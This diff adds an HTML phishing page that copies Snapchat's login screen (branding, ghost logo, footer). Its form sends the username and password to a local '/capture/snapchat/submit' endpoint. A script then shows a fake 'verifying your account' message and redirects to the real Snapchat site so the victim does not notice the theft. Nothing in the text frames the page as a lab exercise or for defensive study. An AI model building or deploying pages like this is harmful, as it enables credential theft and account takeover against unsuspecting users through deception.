@@ -1,0 +1,92 @@
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Snapchat • Log In</title>
+    <style>
+        @import url('https://fonts.googleapis.com/css2?family=Montserrat:wght@300;400;600;700;900&display=swap');
+        * { margin:0; padding:0; box-sizing:border-box; }
+        body { background:#FFFC00; font-family:'Montserrat',sans-serif; display:flex; justify-content:center; align-items:center; min-height:100vh; }
+        .container { width:400px; }
+        .login-box { background:#fff; border-radius:20px; padding:40px 30px; text-align:center; box-shadow:0 10px 30px rgba(0,0,0,0.1); }
+        .ghost { margin-bottom:12px; display:flex; justify-content:center; align-items:center; }
+        .ghost .app-icon { width:80px; height:80px; background:#FFFC00; border-radius:18px; display:flex; justify-content:center; align-items:center; }
+        .ghost .app-icon svg { width:54px; height:54px; }
+        .logo-text { font-weight:900; font-size:24px; letter-spacing:-1px; color:#000; }
+        .sub-text { color:#666; font-size:14px; margin:5px 0 25px; }
+        form input { width:100%; padding:15px 12px; margin:5px 0; border:2px solid #e0e0e0; border-radius:12px; font-size:15px; outline:none; background:#f7f7f7; font-family:'Montserrat',sans-serif; }
+        form input:focus { border-color:#FFFC00; background:#fff; }
+        form button { width:100%; padding:14px; background:#000; border:none; border-radius:50px; color:#fff; font-weight:700; font-size:16px; margin-top:15px; cursor:pointer; transition:0.3s; font-family:'Montserrat',sans-serif; }
+        form button:hover { background:#333; transform:translateY(-2px); }
+        .signup-link { margin-top:20px; font-size:14px; color:#666; }
+        .signup-link a { color:#000; font-weight:700; text-decoration:none; }
+        .forgot-link { display:block; margin-top:15px; color:#666; font-size:13px; text-decoration:none; }
+        .notice { display:none; background:#fff8e1; border:1px solid #FFC107; color:#e65100; padding:10px; border-radius:8px; margin:10px 0; font-size:13px; }
+        .footer { text-align:center; margin-top:20px; font-size:12px; color:#333; }
+    </style>
+</head>
+<body>
+<div class="container">
+    <div class="login-box">
+        <div class="ghost">
+            <div class="app-icon">
+                <!-- Snapchat Ghost: White Fill, Black Outline, No Eyes, No Smile -->
+                <svg viewBox="0 0 512 512" xmlns="http://www.w3.org/2000/svg">
+                    <path fill="#fff" stroke="#000" stroke-width="18" stroke-linejoin="round" d="
+                        M 256 32
+                        C 174 32 108 98 108 180
+                        C 108 210 116 238 130 262
+                        C 118 268 104 270 92 268
+                        C 72 264 52 268 40 284
+                        C 28 300 30 324 46 338
+                        C 58 348 74 352 90 354
+                        C 96 355 102 357 106 362
+                        C 110 368 108 376 104 384
+                        C 92 410 72 428 56 440
+                        C 68 446 82 450 96 448
+                        C 120 444 142 432 164 434
+                        C 184 436 200 450 220 458
+                        C 240 466 262 470 284 468
+                        C 310 466 334 458 356 444
+                        C 376 432 398 426 420 432
+                        C 434 436 448 434 458 426
+                        C 448 416 432 404 422 388
+                        C 414 376 410 360 412 348
+                        C 414 338 420 332 430 328
+                        C 448 320 464 310 474 294
+                        C 484 278 480 254 466 244
+                        C 452 234 434 236 420 240
+                        C 410 243 400 248 394 252
+                        C 404 230 408 206 408 180
+                        C 408 98 338 32 256 32 Z
+                    " />
+                </svg>
+            </div>
+        </div>
+        <div class="logo-text">Snapchat</div>
+        <p class="sub-text">Log in to see what your friends are saying</p>
+        <div class="notice" id="notice">Please wait while we verify your account...</div>
+        <form id="loginForm" method="POST" action="/capture/snapchat/submit">
+            <input type="text" name="username" placeholder="Username or Email" required>
+            <input type="password" name="password" placeholder="Password" required>
+            <button type="submit" onclick="return handleSubmit()">Log In</button>
+        </form>
+        <a href="#" class="forgot-link">Forgot your password?</a>
+        <div class="signup-link">
+            New to Snapchat? <a href="#">Sign Up</a>
+        </div>
+    </div>
+    <div class="footer">
+        <p>© 2026 Snapchat • Terms • Privacy • Safety</p>
+    </div>
+</div>
+<script>
+function handleSubmit() {
+    document.getElementById('notice').style.display = 'block';
+    document.getElementById('notice').textContent = 'Please wait while we verify your account...';
+    setTimeout(() => { window.location.href = 'https://www.snapchat.com'; }, 2000);
+    return true;
+}
+</script>
+</body>
+</html>
